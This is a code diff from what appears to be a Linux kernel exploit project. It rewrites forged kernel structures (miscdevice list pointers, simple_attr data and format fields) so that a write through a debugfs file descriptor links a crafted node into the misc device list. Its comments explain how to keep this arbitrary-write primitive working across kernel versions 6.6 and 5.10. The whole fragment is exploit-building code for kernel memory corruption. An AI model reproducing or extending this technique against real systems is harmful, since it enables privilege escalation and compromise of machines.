@@ -945,7 +945,15 @@ namespace ghostlock::support {
                 /* DIAGNOSTIC (control 4): GhostSam's seed red line -- next
                  * stays the second node, prev is 0. */
                 put64(cp, plan.miscdevice_list + 8, 0);
-                put64(cp, plan.simple_attr_data, c + plan.miscdevice_minor);
+                /* C.data points at the write target (misc_list.next), not at
+                 * C.minor. The stage's first write through fd_c is then a
+                 * plain debugfs_u64_set that promotes the second node to the
+                 * list head before it is opened, so the carrier never depends
+                 * on the insert's walk leaving C.list.next intact (6.6 relinks
+                 * the inserted value and destroys that link; 5.10 does not).
+                 * A family-independent protocol: it uses only simple_attr_write
+                 * and the profile's debugfs_u64_set, no PI walk. */
+                put64(cp, plan.simple_attr_data, write_layout.left);
                 put64(cp, plan.simple_attr_fmt, fmt);
                 put32(dp, plan.miscdevice_minor, plan.second_minor);
                 put64(dp, plan.miscdevice_fops, fops);
